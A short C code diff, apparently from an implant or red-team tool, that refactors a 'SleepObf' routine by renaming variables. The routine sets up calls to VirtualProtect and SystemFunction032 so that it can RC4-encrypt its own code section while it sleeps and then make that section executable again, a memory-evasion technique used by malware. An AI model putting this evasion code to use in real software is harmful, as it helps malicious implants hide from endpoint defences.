@@ -83,12 +83,12 @@ void SleepObf(uint32_t time) {
 
                 uint64_t ProtVal = 0;
                 ProtRW.Rip = API.VirtualProtect;
-                ProtRW.Rcx = TextAddress;
-                ProtRW.Rdx = TextSize;
+                ProtRW.Rcx = Text.addr;
+                ProtRW.Rdx = Text.size;
                 ProtRW.R8 = 0x04;  // PAGE_READWRITE
                 ProtRW.R9 = &ProtVal;
 
-                USTRING t = { TextSize, TextSize, TextAddress };
+                USTRING t = { Text.size, Text.size, Text.addr };
 
                 Encode.Rip = pSystemFunction032;
                 Encode.Rcx = &t;
@@ -104,8 +104,8 @@ void SleepObf(uint32_t time) {
                 Decode.Rdx = &key;
 
                 ProtRX.Rip = API.VirtualProtect;
-                ProtRX.Rcx = TextAddress;
-                ProtRX.Rdx = TextSize;
+                ProtRX.Rcx = Text.addr;
+                ProtRX.Rdx = Text.size;
                 ProtRX.R8 = 0x20;  // PAGE_EXECUTE_READ
                 ProtRX.R9 = &ProtVal;
 
